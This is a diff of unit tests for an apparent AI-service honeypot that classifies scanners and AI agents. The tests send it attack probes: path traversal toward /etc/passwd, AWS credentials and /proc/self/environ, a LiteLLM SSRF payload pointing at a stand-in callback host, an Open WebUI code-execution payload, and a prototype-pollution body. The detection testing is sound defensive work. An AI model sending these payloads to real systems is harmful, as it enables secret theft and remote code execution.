@@ -468,8 +468,8 @@ class AgentPotTests(unittest.TestCase):
         self.assertEqual(status, 200)
 
         records = [json.loads(l) for l in self.log_path.read_text(encoding="utf-8").splitlines()]
-        # /api/version classifies caller as llmjacker_key_harvester; OPTIONS /mcp upgrades to mcp_tool_seeker
-        self.assertEqual(records[1]["attacker_persona"], "llmjacker_key_harvester")
+        # /api/version classifies caller as llm_inference_hijacker; OPTIONS /mcp upgrades to mcp_tool_seeker
+        self.assertEqual(records[1]["attacker_persona"], "llm_inference_hijacker")
         self.assertEqual(records[2]["attacker_persona"], "mcp_tool_seeker")
         # Replaying the extracted staging_bearer_token fires canary_token_replayed + autonomous_ai_agent
         self.assertEqual(records[-1]["agentic_signal"], "canary_token_replayed")
@@ -1193,9 +1193,9 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
         self.assertFalse(replay_rec["cross_ip_replay"])
         self.assertEqual(replay_rec["canary_surface"], "read_config_bearer")
 
-        # Benign MCP client on same IP stays uncontaminated
+        # Benign MCP client on same IP stays uncontaminated (suspicious_ai_recon, not malicious_agent)
         benign_mcp_rec = records[5]
-        self.assertEqual(benign_mcp_rec["intent_verdict"], "other_automated")
+        self.assertEqual(benign_mcp_rec["intent_verdict"], "suspicious_ai_recon")
         self.assertEqual(benign_mcp_rec["agent_score"], 15)
         self.assertEqual(benign_mcp_rec["actor_class"], "probe")
 
@@ -1439,11 +1439,13 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
         self.assertIn("ops_stg_", ghost_body)
 
         records = self._records(log_path)
-        # Invariance check on initialize: passive wire fields logged, verdict stays other_automated
+        # Invariance check on initialize: passive wire fields logged, verdict stays suspicious_ai_recon
         self.assertEqual(records[0]["mcp_wire_version"], "mcp-2025-11-25")
+        self.assertEqual(records[0]["mcp_version_label"], "2025-11-25 (Latest: Async Tasks & Teardown)")
+        self.assertEqual(records[0]["mcp_lifecycle_action"], "Handshake: Negotiate Capabilities")
         self.assertEqual(records[0]["mcp_jsonrpc_id_type"], "str")
         self.assertEqual(records[0]["mcp_key_order"], "jsonrpc|id|method|params")
-        self.assertEqual(records[0]["intent_verdict"], "other_automated")
+        self.assertEqual(records[0]["intent_verdict"], "suspicious_ai_recon")
         self.assertEqual(records[1]["mcp_jsonrpc_id_type"], "int")
         self.assertEqual(records[2]["agentic_signal"], "mcp_resource_read")
         self.assertEqual(records[3]["agentic_signal"], "canary_token_replayed")
@@ -1629,7 +1631,8 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
         rec = self._records(log_path)[-1]
         self.assertTrue(rec.get("js_runtime_executed"))
         self.assertEqual(rec["traffic_subtype"], "headless_browser_recon")
-        self.assertEqual(rec["intent_verdict"], "other_automated")
+        self.assertEqual(rec["intent_verdict"], "suspicious_ai_recon")
+        self.assertEqual(rec["attacker_persona"], "headless_js_crawler")
 
         # Verify /health alias on 8000 (200) vs 11434 (404)
         for ext_port, expected in ((8000, 200), (11434, 404)):
@@ -1777,7 +1780,7 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
             try:
                 conn = http.client.HTTPConnection("127.0.0.1", srv.server_port, timeout=3)
                 for verb in ("PUT", "DELETE", "PATCH"):
-                    conn.request(verb, "/mcp", body=b"{}", headers={"Content-Type": "application/json"})
+                    conn.request(verb, "/v1/models", body=b"{}", headers={"Content-Type": "application/json"})
                     resp = conn.getresponse()
                     body = resp.read().decode("utf-8")
                     self.assertEqual(resp.status, 405)
@@ -1797,8 +1800,8 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
                 conn.close()
 
                 records = self._records(lp)
-                self.assertEqual([r["method"] for r in records], ["PUT", "DELETE", "PATCH"])
-                self.assertTrue(all(r["status_code"] == 405 for r in records))
+                self.assertEqual([r["method"] for r in records], ["PUT", "DELETE", "PATCH", "PROPFIND"])
+                self.assertEqual([r["status_code"] for r in records], [405, 405, 405, 501])
             finally:
                 srv.shutdown()
                 srv.server_close()
@@ -1853,6 +1856,7 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
             "/gradio_api/file=../../../../boot.ini",
             "/@fs/etc/passwd",
             "/webpack-dev-server/../../../../etc/passwd",
+            "/../../../../Windows/win.ini",
         ):
             self.assertEqual(self._req(port, p, headers={"User-Agent": "curl/8"})[0], 404)
 
@@ -1863,8 +1867,13 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
         self.assertNotEqual(ua_rot_rec["traffic_subtype"], "headless_browser_recon")
         self.assertEqual(ua_rot_rec["signal_tier"], "tier3_generic_noise")
 
+        dev_lfi_rec = records[-2]
+        self.assertEqual(dev_lfi_rec["exploit_class"], "ai_ui_and_devserver_lfi")
+        self.assertEqual(dev_lfi_rec["signal_tier"], "tier2_ai_targeted")
+
         trav_rec = records[-1]
         self.assertEqual(trav_rec["agentic_signal"], "path_traversal_probe")
+        self.assertEqual(trav_rec["exploit_class"], "commodity_os_cms_lfi")
         self.assertEqual(trav_rec["intent_verdict"], "malicious_agent")
         self.assertEqual(trav_rec["attacker_persona"], "web_exploit_scanner")
         self.assertNotEqual(trav_rec["attacker_persona"], "autonomous_ai_agent")
@@ -1966,11 +1975,225 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
         self.assertEqual(records[0]["agentic_signal"], "ai_stack_env_probe")
         self.assertEqual(records[0]["traffic_subtype"], "ai_cred_harvester")
         self.assertEqual(records[0]["signal_tier"], "tier1_confirmed_ai")
-        self.assertEqual(records[0]["attacker_persona"], "llmjacker_key_harvester")
+        self.assertEqual(records[0]["attacker_persona"], "ai_cred_harvester")
         self.assertEqual(records[2]["agentic_signal"], "canary_token_replayed")
         self.assertEqual(records[2]["canary_surface"], "ai_stack_dotenv_litellm_key")
         self.assertEqual(records[2]["attacker_persona"], "autonomous_ai_agent")
         self.assertEqual(records[2]["signal_tier"], "tier1_confirmed_ai")
+
+    def test_iter007_ai_platform_exploits_authentic_401_403_and_6way_exploit_class(self) -> None:
+        _, port, log_path = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+
+        # 1. LiteLLM Proxy external_account SSRF/LFI probe -> authentic 401 auth_error + ai_platform_rce_ssrf
+        status, _, ltm_raw = self._req(
+            port,
+            "/utils/transform_request",
+            method="POST",
+            body={
+                "call_type": "completion",
+                "request_body": {
+                    "model": "vertex_ai/gemini-2.0-flash",
+                    "messages": [{"role": "user", "content": "hi"}],
+                    "vertex_credentials": {
+                        "type": "external_account",
+                        "token_url": "https://oast.example.invalid/v/cb",
+                        "credential_source": {"file": "/proc/self/environ"},
+                    },
+                },
+            },
+            headers={"User-Agent": "curl/8.18.0"},
+        )
+        self.assertEqual(status, 401)
+        self.assertEqual(json.loads(ltm_raw)["error"]["type"], "auth_error")
+
+        # 2. Open WebUI Python sandbox RCE -> authentic 401 Not authenticated + ai_platform_rce_ssrf
+        status, _, code_raw = self._req(
+            port,
+            "/api/v1/utils/code/execute",
+            method="POST",
+            body={"code": "import os;print(os.popen('id').read())"},
+            headers={"User-Agent": "curl/8.18.0"},
+        )
+        self.assertEqual(status, 401)
+        self.assertEqual(json.loads(code_raw)["detail"], "Not authenticated")
+
+        # 3. Open WebUI unauthenticated signup -> 403 disabled on POST, 405 on GET + ai_auth_takeover
+        status, _, signup_raw = self._req(
+            port,
+            "/api/v1/auths/signup",
+            method="POST",
+            body={"name": "probe", "email": "probe@example.invalid", "password": " TestPass!123 "},
+            headers={"User-Agent": "signup-bot/1.0"},
+        )
+        self.assertEqual(status, 403)
+        self.assertEqual(json.loads(signup_raw)["detail"], "Sign up is currently disabled")
+        self.assertEqual(self._req(port, "/api/v1/auths/signup", headers={"User-Agent": "signup-bot/1.0"})[0], 405)
+
+        # 4. Cloud IAM / container secret LFI (both path and query-string traversal) -> cloud_and_ai_secret_lfi
+        self.assertEqual(
+            self._req(port, "/assets/../../../../root/.aws/credentials", headers={"User-Agent": "lfi-cred/1.0"})[0],
+            404,
+        )
+        self.assertEqual(
+            self._req(port, "/download?file=../../../../proc/self/environ", headers={"User-Agent": "lfi-cred/1.0"})[0],
+            404,
+        )
+
+        # 5. RSC Flight prototype pollution -> framework_proto_rce
+        rsc_payload = (
+            b'------WebKitFormBoundary7MA4YWxkTrZu0gW\r\n'
+            b'Content-Disposition: form-data; name="0"\r\n\r\n'
+            b'{"then":"$1:__proto__:then","status":"resolved_model"}\r\n'
+            b'------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n'
+        )
+        self.assertEqual(
+            self._req(
+                port,
+                "/",
+                method="POST",
+                body=rsc_payload,
+                headers={
+                    "Content-Type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW",
+                    "User-Agent": "rsc-scan/1.0",
+                },
+            )[0],
+            404,
+        )
+
+        records = self._records(log_path)
+        self.assertEqual(records[0]["agentic_signal"], "litellm_transform_ssrf_probe")
+        self.assertEqual(records[0]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertEqual(records[0]["attacker_persona"], "ai_platform_exploiter")
+        self.assertEqual(records[0]["intent_verdict"], "malicious_agent")
+        self.assertEqual(records[0]["signal_tier"], "tier1_confirmed_ai")
+
+        self.assertEqual(records[1]["agentic_signal"], "openwebui_code_exec_probe")
+        self.assertEqual(records[1]["exploit_class"], "ai_platform_rce_ssrf")
+
+        self.assertEqual(records[2]["agentic_signal"], "openwebui_signup_probe")
+        self.assertEqual(records[2]["exploit_class"], "ai_auth_takeover")
+        self.assertEqual(records[2]["attacker_persona"], "ai_platform_exploiter")
+        self.assertEqual(records[2]["signal_tier"], "tier1_confirmed_ai")
+
+        self.assertEqual(records[4]["agentic_signal"], "cloud_secret_traversal_probe")
+        self.assertEqual(records[4]["exploit_class"], "cloud_and_ai_secret_lfi")
+        self.assertEqual(records[4]["attacker_persona"], "ai_cred_harvester")
+        self.assertEqual(records[4]["signal_tier"], "tier1_confirmed_ai")
+
+        self.assertEqual(records[5]["query_string"], "file=../../../../proc/self/environ")
+        self.assertEqual(records[5]["exploit_class"], "cloud_and_ai_secret_lfi")
+
+        self.assertEqual(records[6]["exploit_class"], "framework_proto_rce")
+        self.assertEqual(records[6]["signal_tier"], "tier2_ai_targeted")
+
+    def test_iter007_descriptive_mcp_versions_lifecycle_actions_and_delete_teardown(self) -> None:
+        _, port, log_path = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+
+        # Walk full Streamable HTTP lifecycle with 2025-03-26 -> notifications -> tools/list -> DELETE /mcp
+        status, hdrs, _ = self._req(
+            port,
+            "/mcp",
+            method="POST",
+            body={
+                "jsonrpc": "2.0",
+                "id": 1,
+                "method": "initialize",
+                "params": {"protocolVersion": "2025-03-26", "clientInfo": {"name": "inspector", "version": "2.0"}},
+            },
+            headers={"User-Agent": "mcp-audit/1.0"},
+        )
+        self.assertEqual(status, 200)
+        sid = hdrs["Mcp-Session-Id"]
+        s_hdrs = {"User-Agent": "mcp-audit/1.0", "Mcp-Session-Id": sid}
+
+        self.assertEqual(
+            self._req(port, "/mcp", method="POST", body={"jsonrpc": "2.0", "method": "notifications/initialized"}, headers=s_hdrs)[0],
+            202,
+        )
+        self.assertEqual(
+            self._req(port, "/mcp", method="POST", body={"jsonrpc": "2.0", "id": 2, "method": "tools/list"}, headers=s_hdrs)[0],
+            200,
+        )
+        self.assertEqual(self._req(port, "/mcp", method="DELETE", headers=s_hdrs)[0], 204)
+
+        # Verify Condition 3 invariance: legacy 2024-11-05 handshake produces identical score/class/verdict as 2025-03-26
+        _, h_leg, _ = self._req(
+            port,
+            "/mcp",
+            method="POST",
+            body={"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2024-11-05"}},
+            headers={"User-Agent": "mcp-legacy/1.0"},
+        )
+        self.assertTrue(h_leg.get("Mcp-Session-Id"))
+
+        records = self._records(log_path)
+        self.assertEqual(records[0]["mcp_version_label"], "2025-03-26 (Streamable HTTP & OAuth 2.1)")
+        self.assertEqual(records[0]["mcp_lifecycle_action"], "Handshake: Negotiate Capabilities")
+        self.assertEqual(records[1]["mcp_version_label"], "2025-03-26 (Streamable HTTP & OAuth 2.1)")
+        self.assertEqual(records[1]["mcp_lifecycle_action"], "Handshake: Confirm Session Ready")
+        self.assertEqual(records[2]["mcp_version_label"], "2025-03-26 (Streamable HTTP & OAuth 2.1)")
+        self.assertEqual(records[2]["mcp_lifecycle_action"], "Discovery: Enumerate Tool Schemas")
+        self.assertEqual(records[3]["status_code"], 204)
+        self.assertEqual(records[3]["mcp_version_label"], "2025-03-26 (Streamable HTTP & OAuth 2.1)")
+        self.assertEqual(records[3]["mcp_lifecycle_action"], "Teardown: Terminate MCP Session (DELETE)")
+
+        self.assertEqual(records[4]["mcp_version_label"], "2024-11-05 (Legacy Dual-Endpoint HTTP+SSE)")
+        self.assertEqual(records[4]["agent_score"], records[0]["agent_score"])
+        self.assertEqual(records[4]["actor_class"], records[0]["actor_class"])
+        self.assertEqual(records[4]["intent_verdict"], records[0]["intent_verdict"])
+
+    def test_iter007_gathering_completeness_query_string_256_cap_and_ollama_port_isolation(self) -> None:
+        tmpdir = tempfile.TemporaryDirectory()
+        lp = Path(tmpdir.name) / "ollama_iso.json"
+        srv = AgentPotServer(("127.0.0.1", 0), JsonlLogger(lp), external_port=11434)
+        th = threading.Thread(target=srv.serve_forever, daemon=True)
+        th.start()
+        try:
+            long_ua = "CustomScanner/" + ("A" * 300)
+            long_hdrs = {"User-Agent": long_ua}
+            for i in range(25):
+                long_hdrs[f"X-Long-Custom-Header-Name-{i:02d}"] = "1"
+
+            # Ollama & OpenAI-compat routes succeed on :11434 and capture query_string + <=256 keyword caps
+            self.assertEqual(self._req(srv.server_port, "/api/tags?verbose=1&limit=10", headers=long_hdrs)[0], 200)
+            self.assertEqual(self._req(srv.server_port, "/v1/models")[0], 200)
+
+            # Non-Ollama product routes (Open WebUI, LiteLLM, Triton, Chroma) return 404 plain text on :11434
+            for non_ollama_path, method in (
+                ("/api/config", "GET"),
+                ("/model/info", "GET"),
+                ("/v2", "GET"),
+                ("/api/v1/collections", "GET"),
+                ("/utils/transform_request", "POST"),
+                ("/v2/repository/models/x/load", "POST"),
+            ):
+                st, hdrs, body = self._req(
+                    srv.server_port,
+                    non_ollama_path,
+                    method=method,
+                    body={} if method == "POST" else None,
+                )
+                self.assertEqual(st, 404, f"expected 404 on :11434 for {method} {non_ollama_path}")
+                self.assertNotIn("Server", hdrs)
+                self.assertIn("404 page not found", body)
+
+            records = self._records(lp)
+            self.assertEqual(records[0]["path"], "/api/tags")
+            self.assertEqual(records[0]["query_string"], "verbose=1&limit=10")
+            self.assertEqual(len(records[0]["user_agent"]), 256)
+            self.assertTrue(records[0]["user_agent_truncated"])
+            self.assertLessEqual(len(records[0]["header_order_sig"]), 256)
+            # Even when :11434 returns 404 on LiteLLM/Triton exploits, signals & exploit_class are still captured!
+            self.assertEqual(records[-2]["agentic_signal"], "litellm_transform_ssrf_probe")
+            self.assertEqual(records[-2]["exploit_class"], "ai_platform_rce_ssrf")
+            self.assertEqual(records[-1]["agentic_signal"], "triton_model_load_probe")
+            self.assertEqual(records[-1]["exploit_class"], "ai_platform_rce_ssrf")
+        finally:
+            srv.shutdown()
+            srv.server_close()
+            srv.jsonl_logger.close()
+            th.join(timeout=2)
+            tmpdir.cleanup()
 
 
 if __name__ == "__main__":
